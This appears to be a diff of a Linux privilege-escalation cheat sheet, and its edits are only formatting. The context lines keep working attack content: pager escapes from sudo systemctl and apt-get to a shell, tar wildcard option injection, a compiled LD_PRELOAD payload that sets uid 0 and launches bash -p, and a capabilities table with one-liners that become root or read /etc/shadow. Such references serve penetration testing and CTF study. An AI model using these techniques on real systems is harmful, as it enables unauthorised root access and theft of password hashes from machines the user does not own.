@@ -74,7 +74,7 @@ sudo systemctl     # then in pager: !sh ; or sudo systemctl link / edit a unit
 sudo apt-get changelog apt  # then !/bin/sh   (apt-get GTFOBins)
 ```
 
-**Argument/wildcard injection** — a rule like `(root) NOPASSWD: /usr/bin/tar czf /backup/* `, or a
+**Argument/wildcard injection** — a rule like `(root) NOPASSWD: /usr/bin/tar czf /backup/*`, or a
 script invoked with `*`, lets you smuggle option args. With `tar`:
 
 ```bash
@@ -95,6 +95,7 @@ If `sudo -l` shows `env_keep+=LD_PRELOAD` (or `LD_LIBRARY_PATH`), and you may ru
 #include <unistd.h>
 void _init(){ unsetenv("LD_PRELOAD"); setgid(0); setuid(0); system("/bin/bash -p"); }
 ```
+
 ```bash
 gcc -fPIC -shared -nostartfiles -o /dev/shm/pe.so pe.c
 sudo LD_PRELOAD=/dev/shm/pe.so /usr/bin/<any-allowed-command>
@@ -177,7 +178,7 @@ capsh --print
 ```
 
 | Capability | Primitive | Exploit |
-|------------|-----------|---------|
+| ------------|-----------|---------|
 | `cap_setuid+ep` | become uid 0 | `./python3 -c 'import os;os.setuid(0);os.system("/bin/bash")'`; perl/ruby/node equivalents |
 | `cap_setgid+ep` | become gid 0 (then read group-readable secrets) | `os.setgid(0)` then access `/etc/shadow` via shadow group on some distros |
 | `cap_dac_read_search+ep` | read ANY file | `./tar -cvf /tmp/s.tar /etc/shadow && tar -xf /tmp/s.tar`; or `gdb`/`vim`/`zip` file-read |
